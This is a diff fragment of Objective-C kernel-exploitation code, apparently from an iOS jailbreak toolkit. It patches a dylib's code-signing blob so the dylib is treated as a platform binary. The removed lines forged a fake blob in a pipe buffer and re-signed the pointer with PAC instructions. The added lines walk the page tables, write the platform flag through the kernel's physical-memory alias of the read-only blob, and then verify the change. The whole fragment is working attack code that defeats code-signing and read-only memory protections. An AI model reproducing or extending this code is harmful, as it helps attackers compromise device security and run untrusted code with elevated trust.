+    if (!TCSReadPtr(kernel, ubcInfo + TCSUbcInfoCsBlobsOffset, &realBlob,
+                    @"ubc_info.cs_blobs")) {
+        return TCSFail(error, 13, @"ubc_info cs_blobs unavailable");
     }
     gCSBlob.realBlob = realBlob;
 
     uint8_t real[TCSFakeBlobBytes];
     memset(real, 0, sizeof(real));
     if (!TCSRead(kernel, realBlob, real, sizeof(real), @"real cs_blob")) {
-        return TCSFail(error, 16, @"real cs_blob read failed");
+        return TCSFail(error, 14, @"real cs_blob read failed");
     }
-    uint32_t blobFlags = 0, signerType = 0;
+    uint32_t blobFlags = 0, signerType = 0, category = 0;
     uint64_t memSize = 0, memKaddr = 0;
-    uint32_t category = 0;
     memcpy(&blobFlags, real + TCSCsBlobFlagsOffset, 4);
     memcpy(&signerType, real + TCSCsBlobSignerTypeOffset, 4);
     memcpy(&memSize, real + TCSCsBlobMemSizeOffset, 8);
@@ -604,95 +648,85 @@ BOOL TCCSBlobPrepareFakePlatformForDylib(NSString *path,
            (unsigned long long)memSize, (unsigned long long)memKaddr,
            (unsigned)platformByte, category);
 
-    uint8_t fake[TCSFakeBlobBytes];
-    memcpy(fake, real, sizeof(fake));
-    fake[TCSCsBlobPlatformFlagsOffset] = (uint8_t)(platformByte | 0x01);
+    NSString *ptovDetail = nil;
+    if (!TCSPtovLoad(kernel, kernel.kernelSlide, &ptovDetail)) {
+        return TCSFail(error, 15, [NSString stringWithFormat:
+            @"ptov table load failed: %@", ptovDetail ?: @"unknown"]);
+    }
+    TCSLog(@"CSBLOB ptov count=%d entries:%@", gTCSPtov.count,
+           ptovDetail ?: @"");
 
-    int pfd[2] = {-1, -1};
-    if (pipe(pfd) != 0) {
+    uint64_t pmap = TCSKernelPmap(kernel, &ptovDetail);
+    if (!pmap) {
+        return TCSFail(error, 16, [NSString stringWithFormat:
+            @"could not resolve pmap: %@", ptovDetail ?: @"unknown"]);
+    }
+    uint64_t blobPa = 0;
+    if (!TCSVAToPA(kernel, pmap, realBlob, &blobPa, &ptovDetail)) {
         return TCSFail(error, 17, [NSString stringWithFormat:
-            @"pipe() failed: %s", strerror(errno)]);
+            @"page table walk failed for cs_blob: %@", ptovDetail ?: @"unknown"]);
     }
-    gCSBlob.pipeRead = pfd[0];
-    gCSBlob.pipeWrite = pfd[1];
-    ssize_t written = write(pfd[1], fake, sizeof(fake));
-    if (written != (ssize_t)sizeof(fake)) {
+    uint64_t aperture = TCSPtovLookup(blobPa);
+    TCSLog(@"CSBLOB pmap=0x%llx blobPa=0x%llx aperture=0x%llx",
+           (unsigned long long)pmap, (unsigned long long)blobPa,
+           (unsigned long long)aperture);
+    if (!aperture || !TCSKernelPointer(aperture)) {
         return TCSFail(error, 18, [NSString stringWithFormat:
-            @"pipe write returned %zd (errno=%d)", written, errno]);
+            @"no physical aperture mapping for pa 0x%llx", (unsigned long long)blobPa]);
     }
-    usleep(20000);
+    gCSBlob.blobPa = blobPa;
+    gCSBlob.apertureBlob = aperture;
 
-    TCFdChain pipeChain = {0};
-    if (!TCSReadFdChain(kernel, proc, pfd[1], &pipeChain, @"pipe")) {
-        return TCSFail(error, 19, @"pipe fd chain walk failed");
+    /* Confirm the alias really is the same physical page as the RO blob. */
+    uint8_t check[32] = {0};
+    if (!TCSRead(kernel, aperture, check, sizeof(check), @"aperture verify")) {
+        return TCSFail(error, 19, @"aperture read failed");
     }
-    uint64_t pipeStruct = pipeChain.data;
-    uint32_t pipeCnt = 0, pipeSize = 0;
-    if (!TCSRead(kernel, pipeStruct + TCSPipeCntOffset, &pipeCnt, 4, @"pipe cnt") ||
-        !TCSRead(kernel, pipeStruct + TCSPipeSizeOffset, &pipeSize, 4, @"pipe size")) {
-        return TCSFail(error, 20, @"pipe fields read failed");
-    }
-    TCSLog(@"CSBLOB pipe=0x%llx cnt=%u size=%u",
-           (unsigned long long)pipeStruct, pipeCnt, pipeSize);
-    if (pipeCnt != (uint32_t)sizeof(fake) || pipeSize < sizeof(fake)) {
-        return TCSFail(error, 21, [NSString stringWithFormat:
-            @"unexpected pipe state cnt=%u size=%u", pipeCnt, pipeSize]);
+    if (memcmp(check, real, sizeof(check)) != 0) {
+        TCSLog(@"CSBLOB aperture mismatch real=%02x%02x%02x%02x alias=%02x%02x%02x%02x",
+               real[0], real[1], real[2], real[3],
+               check[0], check[1], check[2], check[3]);
+        return TCSFail(error, 20, @"aperture content mismatch");
     }
 
-    uint64_t bufferField = pipeStruct + TCSPipeBufferOffset;
-    uint64_t bufferSigned = 0;
-    if (!TCSRead64(kernel, bufferField, &bufferSigned, @"pipe.buffer")) {
-        return TCSFail(error, 22, @"pipe buffer pointer read failed");
+    uint64_t platformAddr = aperture + TCSCsBlobPlatformFlagsOffset;
+    uint64_t alignedVA = platformAddr & ~7ULL;
+    unsigned shift = (unsigned)((platformAddr & 7ULL) * 8);
+    uint64_t oldWord = 0;
+    if (!TCSRead64(kernel, alignedVA, &oldWord, @"platform word")) {
+        return TCSFail(error, 21, @"platform word read failed");
     }
-    uint64_t fakeBlob = TCSAuthPointer(bufferSigned, bufferField, discPipe,
-                                       @"pipe.buffer");
-    if (!fakeBlob) {
-        return TCSFail(error, 23, [NSString stringWithFormat:
-            @"pipe buffer pointer authentication failed raw=0x%llx",
-            (unsigned long long)bufferSigned]);
-    }
-    uint8_t check[16] = {0};
-    if (!TCSRead(kernel, fakeBlob, check, sizeof(check), @"pipe buffer content")) {
-        return TCSFail(error, 24, @"pipe buffer content read failed");
-    }
-    if (memcmp(check, fake, sizeof(check)) != 0) {
-        return TCSFail(error, 25, @"pipe buffer content mismatch");
-    }
-    gCSBlob.fakeBlob = fakeBlob;
-
-    uint64_t modifier = (csField & 0x0000ffffffffffffULL) |
-        ((uint64_t)discCsBlob << 48);
-    uint64_t newSigned = TCSPacda(fakeBlob, modifier);
-    uint64_t selfCheck = TCSAutda(newSigned, modifier);
-    if (selfCheck != fakeBlob) {
-        return TCSFail(error, 26, [NSString stringWithFormat:
-            @"pacda/autda self-check failed in=0x%llx out=0x%llx signed=0x%llx",
-            (unsigned long long)fakeBlob, (unsigned long long)selfCheck,
-            (unsigned long long)newSigned]);
-    }
-
-    uint64_t fieldKrW = TCSCanonicalize(csField);
-    gCSBlob.fieldAddress = fieldKrW;
-    gCSBlob.oldSigned = blobSigned;
-    gCSBlob.newSigned = newSigned;
-    BOOL wrote = [kernel write64:fieldKrW value:newSigned observed:NO];
+    uint64_t newWord = oldWord | (1ULL << shift);
+    BOOL wrote = [kernel write64:alignedVA value:newWord observed:NO];
     uint64_t verify = 0;
-    BOOL readBack = TCSRead64(kernel, fieldKrW, &verify, @"cs_blobs verify");
-    if (!wrote || !readBack || verify != newSigned) {
-        return TCSFail(error, 27, [NSString stringWithFormat:
-            @"cs_blobs write failed wrote=%d readBack=%d verify=0x%llx",
-            wrote, readBack, (unsigned long long)verify]);
+    BOOL readBack = TCSRead64(kernel, alignedVA, &verify, @"platform word verify");
+    if (!wrote || !readBack || verify != newWord) {
+        return TCSFail(error, 22, [NSString stringWithFormat:
+            @"aperture write failed wrote=%d readBack=%d verify=0x%llx want=0x%llx",
+            wrote, readBack, (unsigned long long)verify,
+            (unsigned long long)newWord]);
     }
+    /* Also confirm the RO mapping itself now observes the change. */
+    uint8_t rebound = 0;
+    if (TCSRead(kernel, realBlob + TCSCsBlobPlatformFlagsOffset, &rebound, 1,
+                @"ro readback")) {
+        TCSLog(@"CSBLOB platform byte ro-view=0x%x (was 0x%x)",
+               (unsigned)rebound, (unsigned)platformByte);
+    }
+
+    gCSBlob.patchAlignedVA = alignedVA;
+    gCSBlob.oldWord = oldWord;
+    gCSBlob.newWord = newWord;
+    gCSBlob.oldPlatformByte = platformByte;
     gCSBlob.installed = YES;
 
     NSString *summary = [NSString stringWithFormat:
-        @"vnode=0x%llx ubi=0x%llx real=0x%llx fake=0x%llx signed=0x%llx "
-        @"category=%u platformByte=0x%x",
-        (unsigned long long)TCSCanonicalize(vnode),
-        (unsigned long long)TCSCanonicalize(ubcInfo),
-        (unsigned long long)TCSCanonicalize(realBlob),
-        (unsigned long long)TCSCanonicalize(fakeBlob),
-        (unsigned long long)newSigned, category, (unsigned)platformByte];
+        @"vnode=0x%llx ubi=0x%llx blob=0x%llx pa=0x%llx aperture=0x%llx "
+        @"platform 0x%x->0x%x category=%u",
+        (unsigned long long)vnode, (unsigned long long)ubcInfo,
+        (unsigned long long)realBlob, (unsigned long long)blobPa,
+        (unsigned long long)aperture, (unsigned)platformByte,
+        (unsigned)(platformByte | 1), category];
     if (summaryOut) *summaryOut = summary;
     TCSLog(@"CSBLOB installed %@", summary);
     if (error) *error = nil;
